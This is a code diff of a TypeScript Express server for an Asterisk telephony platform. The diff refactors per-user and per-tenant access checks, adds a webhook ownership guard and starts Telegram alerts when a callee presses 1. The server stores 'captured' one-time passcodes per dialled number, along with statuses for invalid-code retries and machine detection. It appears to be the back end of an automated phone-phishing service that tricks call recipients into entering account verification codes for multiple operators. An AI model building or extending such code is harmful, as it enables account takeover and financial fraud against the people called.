+              let resolvedTenantId: string | undefined = matchedMemCall?.tenantId;
+              if (!resolvedTenantId && cleanResolvedAgent) {
+                const extNum = parseInt(cleanResolvedAgent, 10);
+                const matched = storedTenants.find((t: any) => extNum >= t.extensionStart && extNum <= t.extensionEnd);
+                if (matched) resolvedTenantId = matched.id;
+              }
+              const resolvedUserId =
+                matchedMemCall?.userId ||
+                resolveUniqueUserIdForExtension(cleanResolvedAgent, resolvedTenantId);
               const statusKey = cleanResolvedAgent ? `${num}_${cleanResolvedAgent}` : num;
               const currentStatus = statusMap[statusKey] || statusMap[num] || 'pending';
 
-              const existingIndex = capturedOtpHistory.findIndex(
-                (r) =>
-                  r.number === num &&
-                  r.otp === code &&
-                  (!cleanResolvedAgent || !r.agent || r.agent === cleanResolvedAgent)
-              );
+              const existingIndex = capturedOtpHistory.findIndex((r) => {
+                if (r.number !== num || r.otp !== code) return false;
+                if (resolvedUserId && r.userId && String(r.userId) !== String(resolvedUserId)) return false;
+                return !cleanResolvedAgent || !r.agent || r.agent === cleanResolvedAgent;
+              });
 
               if (existingIndex >= 0) {
                 capturedOtpHistory[existingIndex].status = currentStatus;
                 if (!capturedOtpHistory[existingIndex].agent && cleanResolvedAgent) {
                   capturedOtpHistory[existingIndex].agent = cleanResolvedAgent;
                 }
-              } else {
-                let resolvedTenantId: string | undefined;
-                if (cleanResolvedAgent) {
-                  const extNum = parseInt(cleanResolvedAgent, 10);
-                  const matched = storedTenants.find((t: any) => extNum >= t.extensionStart && extNum <= t.extensionEnd);
-                  if (matched) resolvedTenantId = matched.id;
+                if (!capturedOtpHistory[existingIndex].userId && resolvedUserId) {
+                  capturedOtpHistory[existingIndex].userId = resolvedUserId;
                 }
+              } else {
                 capturedOtpHistory.unshift({
                   id: 'astdb-' + num + '-' + (cleanResolvedAgent || 'ext') + '-' + code,
                   number: num,
@@ -11696,6 +12602,7 @@ app.get('/api/asterisk/otp/records', async (req, res) => {
                   status: currentStatus,
                   agent: cleanResolvedAgent,
                   tenantId: resolvedTenantId,
+                  ...(resolvedUserId ? { userId: resolvedUserId } : {}),
                 });
                 if (capturedOtpHistory.length > 300) capturedOtpHistory.pop();
               }
@@ -11703,12 +12610,12 @@ app.get('/api/asterisk/otp/records', async (req, res) => {
           }
         }
 
-        // Actualizar estados sincronizados desde AstDB para todos los registros
+        // Actualizar estados sincronizados desde AstDB para los registros sin duplicar propiedad entre usuarios
         for (const r of capturedOtpHistory) {
           const perAgentKey = r.agent ? `${r.number}_${r.agent}` : r.number;
-          if (statusMap[perAgentKey]) {
+          if (statusMap[perAgentKey] && (!r.userId || callStatusStore.get(r.number)?.userId === r.userId)) {
             r.status = statusMap[perAgentKey];
-          } else if (statusMap[r.number] && !r.agent) {
+          } else if (statusMap[r.number] && !r.agent && !r.userId) {
             r.status = statusMap[r.number];
           }
         }
@@ -11746,11 +12653,24 @@ app.all(['/api/asterisk/otp/records/clear', '/api/asterisk/otp/records'], async 
   res.json({ success: true, message: 'Historial y registros de pruebas anteriores eliminados de memoria y de Asterisk.' });
 });
 
-function canUserAccessCall(authUser: any, call: any): boolean {
-  if (!authUser) return false;
-  if (isGlobalAdminUser(authUser)) return true;
+function canUserAccessCall(authUser: any, call: any, strictOwn = false): boolean {
+  if (!authUser || !call) return false;
+  if (!strictOwn && isGlobalAdminUser(authUser)) return true;
 
-  const isOwnCall = Boolean(call?.userId && authUser.id && String(call.userId) === String(authUser.id));
+  if (authUser.tenantId) {
+    if (call.tenantId && String(call.tenantId) !== String(authUser.tenantId)) {
+      return false;
+    }
+  } else if (call.tenantId && !isGlobalAdminUser(authUser)) {
+    return false;
+  }
+
+  // Si la llamada tiene userId propietario, únicamente ese usuario puede verla u operarla
+  if (call.userId) {
+    return Boolean(authUser.id && String(call.userId) === String(authUser.id));
+  }
+
+  // Llamadas sin userId (ej. entrantes o manuales): exigir coincidencia explícita con extensión asignada (nunca ringall/vacío)
   const userAssignedExts = Array.isArray(authUser.assignedExtensions)
     ? authUser.assignedExtensions.map((x: any) => String(x).trim()).filter(Boolean)
     : [];
@@ -11759,47 +12679,10 @@ function canUserAccessCall(authUser: any, call: any): boolean {
     ? callAgent.split('&').map((s: string) => s.trim()).filter(Boolean)
     : [];
 
-  if (authUser.tenantId) {
-    if (call?.tenantId) {
-      if (String(call.tenantId) !== String(authUser.tenantId)) {
-        return false;
-      }
-    } else if (!isOwnCall) {
-      const tenantObj = loadStoredTenants().find((t: any) => String(t.id) === String(authUser.tenantId));
-      const inTenantRange = Boolean(
-        tenantObj &&
-        callAgentParts.some((ext: string) => {
-          const n = parseInt(ext, 10);
-          return !isNaN(n) && n >= Number(tenantObj.extensionStart) && n <= Number(tenantObj.extensionEnd);
-        })
-      );
-      const inAssigned = userAssignedExts.length > 0 && callAgentParts.some((ext: string) => userAssignedExts.includes(ext));
-      if (!inTenantRange && !inAssigned) {
-        return false;
-      }
-    }
-  } else {
-    if (call?.tenantId) return false;
-    if (call?.userId && authUser.id) {
-      if (String(call.userId) !== String(authUser.id)) return false;
-    } else if (!isOwnCall) {
-      if (userAssignedExts.length > 0 && callAgentParts.length > 0) {
-        if (!callAgentParts.some((ext: string) => userAssignedExts.includes(ext))) {
-          return false;
-        }
-      } else {
-        return false;
-      }
-    }
+  if (userAssignedExts.length === 0 || callAgentParts.length === 0) {
+    return false;
   }
-
-  if (!isAdminUser(authUser) && userAssignedExts.length > 0 && !isOwnCall) {
-    const allowed = new Set(userAssignedExts);
-    if (callAgentParts.length > 0 && !callAgentParts.some((ext: string) => allowed.has(ext))) {
-      return false;
-    }
-  }
-  return true;
+  return callAgentParts.some((ext: string) => userAssignedExts.includes(ext));
 }
 
 // Endpoint to inspect live channels on Asterisk with structured channel parsing
@@ -11807,6 +12690,7 @@ app.get('/api/asterisk/live/channels', async (req, res) => {
   try {
     const authUser = (req as any).authUser;
     const authIsGlobalAdmin = isGlobalAdminUser(authUser);
+    const strictOwn = req.query.ownOnly === '1' || req.query.ownOnly === 'true' || !authIsGlobalAdmin;
     let amiOutput = await executeAsteriskCommand('core show channels concise');
 
     const parsedChannels: any[] = [];
@@ -11837,7 +12721,7 @@ app.get('/api/asterisk/live/channels', async (req, res) => {
     if (parsedChannels.length === 0) {
       const now = Date.now();
       for (const call of callStatusStore.values()) {
-        if (!canUserAccessCall(authUser, call)) continue;
+        if (!canUserAccessCall(authUser, call, strictOwn)) continue;
         if (call.status !== 'ended' && call.status !== 'machine' && (now - call.timestamp < 1800000)) {
           const liveDuration = Math.max(0, Math.floor((now - (call.answeredAt || call.startTime || call.timestamp)) / 1000));
           parsedChannels.push({
@@ -11856,16 +12740,28 @@ app.get('/api/asterisk/live/channels', async (req, res) => {
       }
     }
 
-    const filteredChannels = authIsGlobalAdmin
+    const filteredChannels = (!strictOwn && authIsGlobalAdmin)
       ? parsedChannels
       : parsedChannels.filter((ch) => {
-          if (isAdminUser(authUser)) return true;
-          const allowedExts = Array.isArray(authUser?.assignedExtensions) ? authUser.assignedExtensions.map(String) : [];
-          if (allowedExts.length === 0) return true;
-          return allowedExts.some((ext: string) => ch.channel.includes(`/${ext}`) || ch.extension === ext || ch.data.includes(ext));
+          const chCid = String(ch.callerId || '').replace(/[^0-9]/g, '');
+          const chExt = String(ch.extension || '').replace(/[^0-9]/g, '');
+          const matchingCall = Array.from(callStatusStore.values()).find(
+            (c) =>
+              (ch.channel && (c.channel === ch.channel || c.bridgedChannel === ch.channel)) ||
+              (chCid && c.number === chCid) ||
+              (chExt && c.number === chExt)
+          );
+          if (matchingCall) {
+            return canUserAccessCall(authUser, matchingCall, strictOwn);
+          }
+          const allowedExts = Array.isArray(authUser?.assignedExtensions)
+            ? authUser.assignedExtensions.map((x: any) => String(x).trim()).filter(Boolean)
+            : [];
+          if (allowedExts.length === 0) return false;
+          return allowedExts.some((ext: string) => ch.channel.includes(`/${ext}-`) || ch.extension === ext || ch.callerId === ext);
         });
 
-    res.json({ success: true, channels: filteredChannels, raw: authIsGlobalAdmin ? amiOutput : '' });
+    res.json({ success: true, channels: filteredChannels, raw: (!strictOwn && authIsGlobalAdmin) ? amiOutput : '' });
   } catch (err: any) {
     res.json({ success: false, channels: [], raw: '', error: err.message });
   }
@@ -11874,6 +12770,7 @@ app.get('/api/asterisk/live/channels', async (req, res) => {
 // Endpoint to query current state of a destination number
 app.get('/api/asterisk/call/status', async (req, res) => {
   const authUser = (req as any).authUser;
+  const strictOwn = req.query.ownOnly === '1' || req.query.ownOnly === 'true' || !isGlobalAdminUser(authUser);
   const number = String(req.query.number || '').trim().replace(/[^0-9]/g, '');
 
   if (!hasLocalAsterisk && REMOTE_ASTERISK_HTTP && !REMOTE_ASTERISK_HTTP.includes('localhost') && !REMOTE_ASTERISK_HTTP.includes('127.0.0.1') && !req.headers['x-governor-fwd']) {
@@ -11890,11 +12787,11 @@ app.get('/api/asterisk/call/status', async (req, res) => {
         const remoteJson = (await remoteResp.json()) as any;
         if (remoteJson && remoteJson.success) {
           if (number) {
-            const safeCall = remoteJson.call && canUserAccessCall(authUser, remoteJson.call) ? remoteJson.call : null;
+            const safeCall = remoteJson.call && canUserAccessCall(authUser, remoteJson.call, strictOwn) ? remoteJson.call : null;
             return res.json({ success: true, call: safeCall });
           }
           const safeCalls = Array.isArray(remoteJson.calls)
-            ? remoteJson.calls.filter((c: any) => canUserAccessCall(authUser, c))
+            ? remoteJson.calls.filter((c: any) => canUserAccessCall(authUser, c, strictOwn))
             : [];
           return res.json({ success: true, calls: safeCalls });
         }
@@ -11904,7 +12801,7 @@ app.get('/api/asterisk/call/status', async (req, res) => {
 
   if (!number) {
     const list = Array.from(callStatusStore.values())
-      .filter((c) => canUserAccessCall(authUser, c))
+      .filter((c) => canUserAccessCall(authUser, c, strictOwn))
       .map((c) => {
         const isAlive = c.status !== 'ended' && c.status !== 'machine';
         const liveDuration = isAlive
@@ -11916,7 +12813,7 @@ app.get('/api/asterisk/call/status', async (req, res) => {
   }
   const clean10 = number.length === 11 && number.startsWith('1') ? number.substring(1) : number;
   const state = callStatusStore.get(number) || callStatusStore.get(clean10) || callStatusStore.get(`1${clean10}`);
-  if (state && canUserAccessCall(authUser, state)) {
+  if (state && canUserAccessCall(authUser, state, strictOwn)) {
     const isAlive = state.status !== 'ended' && state.status !== 'machine';
     const liveDuration = isAlive
       ? Math.max(0, Math.floor((Date.now() - (state.answeredAt || state.startTime || state.timestamp)) / 1000))
@@ -11929,6 +12826,7 @@ app.get('/api/asterisk/call/status', async (req, res) => {
 // Endpoint to get the currently running active call across all tabs
 app.get('/api/asterisk/call/latest-active', async (req, res) => {
   const authUser = (req as any).authUser;
+  const strictOwn = req.query.ownOnly === '1' || req.query.ownOnly === 'true' || !isGlobalAdminUser(authUser);
 
   if (!hasLocalAsterisk && REMOTE_ASTERISK_HTTP && !REMOTE_ASTERISK_HTTP.includes('localhost') && !REMOTE_ASTERISK_HTTP.includes('127.0.0.1') && !req.headers['x-governor-fwd']) {
     try {
@@ -11942,14 +12840,14 @@ app.get('/api/asterisk/call/latest-active', async (req, res) => {
       if (remoteResp.ok) {
         const remoteJson = (await remoteResp.json()) as any;
         if (remoteJson && remoteJson.success) {
-          const safeCall = remoteJson.call && canUserAccessCall(authUser, remoteJson.call) ? remoteJson.call : null;
+          const safeCall = remoteJson.call && canUserAccessCall(authUser, remoteJson.call, strictOwn) ? remoteJson.call : null;
           return res.json({ success: true, call: safeCall });
         }
       }
     } catch (_) {}
   }
 
-  const allCalls = Array.from(callStatusStore.values()).filter((c) => canUserAccessCall(authUser, c));
+  const allCalls = Array.from(callStatusStore.values()).filter((c) => canUserAccessCall(authUser, c, strictOwn));
   const active = allCalls.reverse().find(
     (c) => c.status !== 'ended' && c.status !== 'machine' && Date.now() - c.timestamp < 1800000
   );
@@ -11979,6 +12877,17 @@ app.all('/api/asterisk/call/status/update', requireInternalOrGlobalAdmin, (req, 
     const clean10 = number.length === 11 && number.startsWith('1') ? number.substring(1) : number;
     const existing =
       callStatusStore.get(number) || callStatusStore.get(clean10) || callStatusStore.get(`1${clean10}`);
+
+    // Prevent stale webhook from an older user's call from overwriting a newer active call by another user
+    if (
+      userid &&
+      existing?.userId &&
+      String(userid) !== String(existing.userId) &&
+      existing.status !== 'ended' &&
+      Date.now() - (existing.startTime || existing.timestamp || 0) < 120000
+    ) {
+      return res.json({ success: true, ignored: 'different_active_user' });
+    }
 
     const normalizedIncomingStatus = status === 'machine' ? 'machine_detected' : status;
     // Preserve recent machine_detected / retrying state if Asterisk hangup 'h' fires immediately after AMD hangup
@@ -12043,6 +12952,9 @@ app.all('/api/asterisk/call/status/update', requireInternalOrGlobalAdmin, (req, 
     callStatusStore.set(number, callState);
     callStatusStore.set(clean10, callState);
     callStatusStore.set(`1${clean10}`, callState);
+    if (effectiveStatus === 'pressed_1') {
+      notifyUserPress1OnTelegram(callState).catch(() => {});
+    }
     console.log(
       `[CALL STATUS NOTIFIER] Destino ${number} -> Estado: ${effectiveStatus} (Causa: ${effectiveCause || 'N/A'}, Dígito: ${digit || callState.digit || 'ninguno'}, Canal: ${channel})`
     );
@@ -12668,6 +13580,7 @@ app.get('/api/asterisk/live/calls', async (req, res) => {
   try {
     const authUser = (req as any).authUser;
     const authIsGlobalAdmin = isGlobalAdminUser(authUser);
+    const strictOwn = req.query.ownOnly === '1' || req.query.ownOnly === 'true' || !authIsGlobalAdmin;
 
     if (!hasLocalAsterisk && REMOTE_ASTERISK_HTTP && !REMOTE_ASTERISK_HTTP.includes('localhost') && !REMOTE_ASTERISK_HTTP.includes('127.0.0.1') && !req.headers['x-governor-fwd']) {
       try {
@@ -12683,7 +13596,7 @@ app.get('/api/asterisk/live/calls', async (req, res) => {
         if (remoteResp.ok) {
           const remoteJson = (await remoteResp.json()) as any;
           if (remoteJson && remoteJson.success && Array.isArray(remoteJson.calls)) {
-            const safeCalls = remoteJson.calls.filter((c: any) => canUserAccessCall(authUser, c));
+            const safeCalls = remoteJson.calls.filter((c: any) => canUserAccessCall(authUser, c, strictOwn));
             return res.json({ success: true, calls: safeCalls });
           }
         }
@@ -12703,7 +13616,7 @@ app.get('/api/asterisk/live/calls', async (req, res) => {
     const userAssignedExts = Array.isArray(authUser?.assignedExtensions)
       ? authUser.assignedExtensions.map((s: any) => String(s).trim()).filter(Boolean)
       : [];
-    const allowedExts = authIsGlobalAdmin || isAdminUser(authUser)
+    const allowedExts = authIsGlobalAdmin
       ? requestedExts
       : (requestedExts.length > 0 && userAssignedExts.length > 0
           ? requestedExts.filter((e) => userAssignedExts.includes(e))
@@ -12714,17 +13627,24 @@ app.get('/api/asterisk/live/calls', async (req, res) => {
       return digits.length === 11 && digits.startsWith('1') ? digits.substring(1) : digits;
     };
 
-    const findMatchingOtp = (num: string, agent?: string) => {
+    const findMatchingOtp = (num: string, agent?: string, callUserId?: string, callTenantId?: string) => {
       const target10 = norm10(num);
       if (!target10) return undefined;
       const cleanAgent = agent && agent !== 'ringall' && agent !== 'all' ? String(agent).trim() : '';
       return capturedOtpHistory.find((r) => {
+        if (!canUserAccessOtpRecord(authUser, r, strictOwn)) return false;
         const rec10 = norm10(r.number);
         const numMatch = rec10 === target10 || r.number === num;
         if (!numMatch) return false;
+        if (callUserId && r.userId && String(r.userId) !== String(callUserId)) return false;
+        if (callUserId && !r.userId && strictOwn) {
+          if (callTenantId && r.tenantId && String(r.tenantId) !== String(callTenantId)) return false;
+          if (!cleanAgent || !r.agent || r.agent !== cleanAgent) return false;
+        }
+        if (callTenantId && r.tenantId && String(r.tenantId) !== String(callTenantId)) return false;
         if (cleanAgent && r.agent && r.agent !== cleanAgent) return false;
         return true;
-      }) || capturedOtpHistory.find((r) => norm10(r.number) === target10);
+      });
     };
 
     // 1. Process from callStatusStore
@@ -12734,7 +13654,7 @@ app.get('/api/asterisk/live/calls', async (req, res) => {
         continue;
       }
 
-      if (!canUserAccessCall(authUser, call)) {
+      if (!canUserAccessCall(authUser, call, strictOwn)) {
         continue;
       }
 
@@ -12759,13 +13679,13 @@ app.get('/api/asterisk/live/calls', async (req, res) => {
         ? '⚡ Ring-All (Todas las Extensiones)'
         : `Ext. ${effectiveAgent}`;
 
-      if (allowedExts.length > 0 && effectiveAgent !== 'ringall') {
+      if (requestedExts.length > 0 && effectiveAgent !== 'ringall' && !(call.userId && authUser?.id && String(call.userId) === String(authUser.id))) {
         const agentParts = String(effectiveAgent).split('&').map((s) => s.trim());
-        const matchesExt = agentParts.some((ext) => allowedExts.includes(ext));
+        const matchesExt = agentParts.some((ext) => requestedExts.includes(ext));
         if (!matchesExt) continue;
       }
 
-      const matchedOtp = findMatchingOtp(call.number, effectiveAgent);
+      const matchedOtp = findMatchingOtp(call.number, effectiveAgent, call.userId, call.tenantId);
       const isAwaitingRetryOtp =
         (call.status === 'otp_invalid' ||
           call.status === 'cancel_invalid' ||
@@ -12846,13 +13766,10 @@ app.get('/api/asterisk/live/calls', async (req, res) => {
       });
     }
 
-    // 2. Discover active channels from Asterisk if available
+    // 2. Discover active channels from Asterisk if available (never leak channels owned by another user)
     try {
       let amiOutput = await executeAsteriskCommand('core show channels concise');
       if (amiOutput) {
-        const tenantScopeObj = (!authIsGlobalAdmin && authUser?.tenantId)
-          ? loadStoredTenants().find((t: any) => String(t.id) === String(authUser.tenantId))
-          : null;
         const lines = amiOutput.split('\n');
         for (const line of lines) {
           const trimmed = line.trim();
@@ -12865,27 +13782,28 @@ app.get('/api/asterisk/live/calls', async (req, res) => {
             const app = parts[5] || '';
             const durSec = parseInt(parts[10] || '0', 10);
 
+            const num = callerIdNum || exten;
+            const num10 = norm10(num);
+            const storeOwnedMatch =
+              (callerIdNum ? (callStatusStore.get(callerIdNum) || callStatusStore.get(num10) || callStatusStore.get(`1${num10}`)) : undefined) ||
+              Array.from(callStatusStore.values()).find((c) => chanName && (c.channel === chanName || c.bridgedChannel === chanName));
+            if (storeOwnedMatch && !canUserAccessCall(authUser, storeOwnedMatch, strictOwn)) {
+              continue;
+            }
+
             // Check if we already have a record for this number or channel
             const existing = list.find(
-              (c) => (callerIdNum && c.number.includes(callerIdNum)) || (chanName && c.channel === chanName)
+              (c) => (callerIdNum && c.number.includes(callerIdNum)) || (chanName && (c.channel === chanName || c.bridgedChannel === chanName))
             );
-            if (!existing && (callerIdNum || exten)) {
-              const num = callerIdNum || exten;
+            if (!existing && num) {
               const chanMatch = chanName.match(/^PJSIP\/([0-9]{2,6})-/i);
               const chanAgent = exten.length <= 5 && /^[0-9]+$/.test(exten) ? exten : (chanMatch?.[1] || '1001');
-              if (!authIsGlobalAdmin) {
-                if (allowedExts.length > 0) {
-                  if (!allowedExts.includes(chanAgent)) continue;
-                } else if (tenantScopeObj) {
-                  const extN = parseInt(chanAgent, 10);
-                  if (isNaN(extN) || extN < Number(tenantScopeObj.extensionStart) || extN > Number(tenantScopeObj.extensionEnd)) {
-                    continue;
-                  }
-                } else {
-                  continue;
-                }
+              const ownerForChan = resolveUniqueUserIdForExtension(chanAgent, queryTenantId || authUser?.tenantId);
+              if (strictOwn) {
+                if (ownerForChan && authUser?.id && ownerForChan !== String(authUser.id)) continue;
+                if (allowedExts.length === 0 || !allowedExts.includes(chanAgent)) continue;
               }
-              const matchedOtp = findMatchingOtp(num, chanAgent);
+              const matchedOtp = findMatchingOtp(num, chanAgent, ownerForChan, queryTenantId || authUser?.tenantId);
               list.push({
                 id: `chan_${chanName}`,
                 number: num,
@@ -12903,6 +13821,7 @@ app.get('/api/asterisk/live/calls', async (req, res) => {
                 holdMusicName: 'Asterisk Default (MOH)',
                 channel: chanName,
                 trunk: 'televox',
+                userId: ownerForChan,
                 isOnHold: app.toLowerCase().includes('musiconhold'),
                 capturedOtp: matchedOtp?.otp,
                 otpStatus: matchedOtp?.status,
@@ -15604,6 +16523,7 @@ async function startServer() {
         }
       } catch (_) {}
     }, 60 * 1000).unref();
+    startTelegramPolling();
     if (!hasLocalAsterisk) {
       return;
     }
